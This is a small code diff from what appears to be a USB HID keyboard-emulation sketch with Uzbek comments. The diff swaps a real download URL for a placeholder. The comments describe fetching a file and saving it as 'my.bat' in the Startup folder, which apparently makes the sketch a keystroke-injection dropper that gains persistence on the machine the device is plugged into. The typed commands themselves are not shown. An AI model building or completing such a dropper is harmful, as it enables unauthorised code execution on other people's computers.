@@ -6,7 +6,7 @@ USBHIDKeyboard Keyboard;
 
 // Yuklab olinadigan faylning TO'LIQ URL manzili va Startup ichidagi nom
 // Yuklab olinadigan fayl URL manzili va Startup ichidagi nomi
-const char* FILE_URL  = "https://file.inclub.uz/api/items/35/download";
+const char* FILE_URL  = "https://.....";
 const char* FILE_NAME = "my.bat";
 
 void typeLine(const String& text) {
